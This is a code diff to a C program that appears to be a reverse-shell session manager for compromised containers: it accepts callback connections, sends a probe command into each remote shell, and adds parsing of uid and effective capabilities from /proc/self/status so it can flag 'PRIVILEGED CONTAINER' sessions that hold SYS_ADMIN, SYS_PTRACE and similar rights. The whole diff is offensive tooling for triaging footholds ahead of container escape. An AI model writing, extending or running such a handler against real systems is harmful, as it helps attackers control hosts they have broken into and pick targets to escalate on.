@@ -1040,18 +1040,73 @@ struct sess {
     int fd;
     char label[80];
     char ip[32];
+    int uid;
+    unsigned long long capeff;
+    int privileged;
+    char lbuf[512];
+    size_t llen;
 };
 
 static struct sess g_sess[PCX_MAX_SESS];
 static int g_nsess = 0;
 static int g_target = -1;
 
+static int capeff_is_privileged(unsigned long long cap)
+{
+    /* capabilities beyond Docker's default set: SYS_ADMIN, NET_ADMIN,
+       SYS_PTRACE, SYS_MODULE, SYS_RAWIO, DAC_READ_SEARCH */
+    const unsigned long long mask = (1ULL << 21) | (1ULL << 12) | (1ULL << 19) |
+                                    (1ULL << 16) | (1ULL << 17) | (1ULL << 2);
+    return (cap & mask) != 0;
+}
+
 static void log_session_list(void)
 {
     fprintf(stderr, "[*] sessions: %d\n", g_nsess);
     for (int i = 0; i < g_nsess; i++) {
-        fprintf(stderr, "   [%d]%s %s (%s)\n", i + 1,
-                i == g_target ? "*" : " ", g_sess[i].label, g_sess[i].ip);
+        struct sess *s = &g_sess[i];
+        const char *tgt = i == g_target ? "*" : " ";
+        if (s->privileged) {
+            fprintf(stderr, "   [%d]%s %s%s%s (%s) uid=%d %s[PRIVILEGED]%s\n", i + 1, tgt,
+                    C_BOLD, s->label, C_RESET, s->ip, s->uid, C_RED, C_RESET);
+        } else {
+            fprintf(stderr, "   [%d]%s %s (%s) uid=%d\n", i + 1, tgt, s->label, s->ip, s->uid);
+        }
+    }
+}
+
+/* Feed session output through a per-session line buffer. Internal probe
+ * lines (UID=/GID=/CAPEFF=) are consumed to detect privileged containers. */
+static void sess_feed(struct sess *s, const char *data, size_t n)
+{
+    for (size_t i = 0; i < n; i++) {
+        char c = data[i];
+        if (s->llen < sizeof(s->lbuf) - 1)
+            s->lbuf[s->llen++] = c;
+        if (c == '\n' || s->llen >= sizeof(s->lbuf) - 1) {
+            s->lbuf[s->llen] = 0;
+            size_t l = s->llen;
+            while (l && (s->lbuf[l - 1] == '\n' || s->lbuf[l - 1] == '\r'))
+                s->lbuf[--l] = 0;
+            if (strncmp(s->lbuf, "UID=", 4) == 0) {
+                s->uid = atoi(s->lbuf + 4);
+            } else if (strncmp(s->lbuf, "GID=", 4) == 0) {
+                /* ignore */
+            } else if (strncmp(s->lbuf, "CAPEFF=", 7) == 0) {
+                s->capeff = strtoull(s->lbuf + 7, NULL, 16);
+                s->privileged = capeff_is_privileged(s->capeff);
+                if (s->privileged) {
+                    fprintf(stderr, "%s%s[%s] *** PRIVILEGED CONTAINER *** uid=%d CapEff=0x%llx%s\n",
+                            C_BOLD, C_RED, s->label, s->uid, s->capeff, C_RESET);
+                } else {
+                    fprintf(stderr, "[%s] uid=%d CapEff=0x%llx (not privileged)\n",
+                            s->label, s->uid, s->capeff);
+                }
+            } else if (s->lbuf[0]) {
+                fprintf(stderr, "[%s] %s\n", s->label, s->lbuf);
+            }
+            s->llen = 0;
+        }
     }
 }
 
@@ -1158,8 +1213,7 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
                     continue;
                 }
                 buf[n] = 0;
-                fprintf(stderr, "[%s] %s", g_sess[i].label, buf);
-                if (buf[n - 1] != '\n') fprintf(stderr, "\n");
+                sess_feed(&g_sess[i], buf, (size_t)n);
             }
         }
 
@@ -1191,13 +1245,21 @@ static int run_manager(int lfd, int max_sess, const char *libc_opt, const char *
                 close(fd);
                 continue;
             }
+            memset(&g_sess[g_nsess], 0, sizeof(g_sess[g_nsess]));
             g_sess[g_nsess].fd = fd;
+            g_sess[g_nsess].uid = -1;
             snprintf(g_sess[g_nsess].label, sizeof(g_sess[g_nsess].label), "%s", label);
             snprintf(g_sess[g_nsess].ip, sizeof(g_sess[g_nsess].ip), "%s", ip);
             g_nsess++;
             fprintf(stderr, "[mgr] SESSION %d accepted container=%s peer=%s (active=%d/%d)\n",
                     g_nsess, label, ip, g_nsess, max_sess);
-            const char *probe = "echo PCX_READY; id 2>/dev/null || /bin/busybox id 2>/dev/null; hostname 2>/dev/null || /bin/busybox hostname 2>/dev/null\n";
+            const char *probe =
+                "echo PCX_READY; "
+                "id 2>/dev/null || /bin/busybox id 2>/dev/null; "
+                "while read k v r; do case \"$k\" in "
+                "\"Uid:\") echo UID=$v;; \"Gid:\") echo GID=$v;; "
+                "\"CapEff:\") echo CAPEFF=$v;; esac; done < /proc/self/status; "
+                "hostname 2>/dev/null || /bin/busybox hostname 2>/dev/null\n";
             (void)send(fd, probe, strlen(probe), MSG_NOSIGNAL);
         }
 
